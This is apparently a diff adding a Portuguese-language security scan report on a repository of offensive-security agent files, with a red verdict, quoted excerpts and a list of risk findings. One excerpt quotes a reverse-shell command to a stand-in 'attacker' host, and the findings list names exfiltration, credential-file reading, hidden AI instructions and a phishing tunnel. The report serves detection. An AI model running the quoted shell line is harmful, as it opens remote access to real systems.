@@ -1,0 +1,159 @@
+[
+ {
+  "commit": "e5d7aa02c4c0c29a90e4789034b45e0cb7488e89",
+  "data": "2026-12-25",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "agents/container-breakout.md",
+    148,
+    "(gdb) call (int)system(\"/bin/sh -c '/bin/bash -i >& /dev/tcp/attacker/4444 0>&1'\")"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "agents/credential-tester.md",
+    59,
+    "- <U+0060>1800<U+0060> : sha512crypt (Linux /etc/shadow)"
+   ],
+   [
+    "Permissão ampla ou proteção desligada",
+    "agents/crypto-analyzer.md",
+    42,
+    "(<U+0060>verify=False<U+0060>, <U+0060>InsecureSkipVerify<U+0060>), pinning gaps, mixed content."
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "agents/forensics-analyst.md",
+    165,
+    "vol -f memory.raw windows.registry.printkey.PrintKey --key \"Software\\Microsoft\\Windows\\CurrentVersion\\Run\""
+   ],
+   [
+    "Envio de dado para fora",
+    "agents/phishing-operator.md",
+    348,
+    "# Interactive menu: choose platform, get a tunneled URL via ngrok or serveo"
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "agents/supply-chain-auditor.md",
+    111,
+    "- pip: <U+0060>--index-url<U+0060> versus <U+0060>--extra-index-url<U+0060> (the latter is the dangerous one; it merges indexes and prefers the higher version)"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "agents/container-breakout.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "agents/phishing-operator.md"
+   ],
+   [
+    "alto",
+    "Fala em sequestrar arquivos e cobrar resgate",
+    "agents/malware-analyst.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "agents/container-breakout.md"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "agents/forensics-analyst.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "agents/credential-tester.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "agents/credential-tester.md"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "agents/crypto-analyzer.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "agents/supply-chain-auditor.md"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "agents/forensics-analyst.md"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "CHANGELOG.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/validate.yml"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "agents/credential-tester.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "agents/container-breakout.md"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "agents/code-auditor.md"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "agents/_scope-guard.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "agents/container-breakout.md"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "docs/FINDINGS-DB.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "agents/_scope-guard.md"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "agents/ad-attacker.md"
+   ]
+  ]
+ }
+]
